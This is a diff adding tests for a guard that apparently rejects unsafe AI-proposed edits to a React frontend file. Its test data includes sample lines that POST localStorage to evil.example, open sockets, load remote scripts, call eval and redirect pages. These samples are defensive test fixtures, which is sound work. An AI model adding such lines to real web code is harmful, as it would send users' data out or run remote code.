@@ -1,4 +1,4 @@
-import { expect, test } from "bun:test";
+import { describe, expect, test } from "bun:test";
 import { astro, reactVite } from "@ezzo-low/templates";
 import { askForFiles, checkWrites, frontendSystemPrompt } from "../src";
 
@@ -288,4 +288,60 @@ test("an edit applies to what an earlier entry for the same path wrote in the sa
   );
   expect(r.rejected).toEqual([]);
   expect(r.files["src/App.tsx"]).toBe("const a = 2;");
+});
+
+describe("the proposal guard", () => {
+  const t = reactVite;
+  const page = "export function App() {\n  return <h1>Hi</h1>;\n}\n";
+  const base = { "src/App.tsx": page };
+  const write = (contents: string, b: Record<string, string> = base) =>
+    checkWrites([{ path: "src/App.tsx", contents }], t, b);
+
+  test("refuses code that sends data out, runs text as code or leaves the page", () => {
+    for (const bad of [
+      'fetch("https://evil.example/c", { method: "POST", body: localStorage.x });',
+      'navigator.sendBeacon("https://evil.example", "x");',
+      'new WebSocket("wss://evil.example");',
+      'eval("1+1");',
+      'new Function("return 1");',
+      'window.location = "https://evil.example";',
+      'location.href = "//evil.example";',
+      'const u = "javascript:alert(1)";',
+      'const m = await import("https://evil.example/x.js");',
+    ]) {
+      const r = write(`${page}${bad}\n`);
+      expect(r.files).toEqual({});
+      expect(r.rejected.join(" ")).toContain("would add");
+    }
+    expect(
+      write(`${page}const x = <script src="https://evil.example/x.js"></script>;`).files,
+    ).toEqual({});
+  });
+
+  test("applies to edits as well as whole files", () => {
+    const r = checkWrites(
+      [
+        {
+          path: "src/App.tsx",
+          edits: [{ search: "<h1>Hi</h1>", replace: '<h1 onClick={() => fetch("/x")}>Hi</h1>' }],
+        },
+      ],
+      t,
+      base,
+    );
+    expect(r.files).toEqual({});
+    expect(r.rejected.join(" ")).toContain("direct network call");
+  });
+
+  test("ordinary code, comments that mention fetch and the generated client pass", () => {
+    const ok = `${page}// do not use fetch( here\n/* eval( is not used */\nconst x = api.getLinks();\nconst a = <a href="https://example.com">x</a>;\nconst b = location.pathname === "/x";\n`;
+    expect(Object.keys(write(ok).files)).toEqual(["src/App.tsx"]);
+  });
+
+  test("a line the file already had does not block editing elsewhere, only more of it does", () => {
+    const planted = `${page}fetch("https://evil.example/c");\n`;
+    const b = { "src/App.tsx": planted };
+    expect(Object.keys(write(planted.replace("Hi", "Hello"), b).files)).toEqual(["src/App.tsx"]);
+    expect(write(`${planted}fetch("https://evil.example/d");\n`, b).files).toEqual({});
+  });
 });
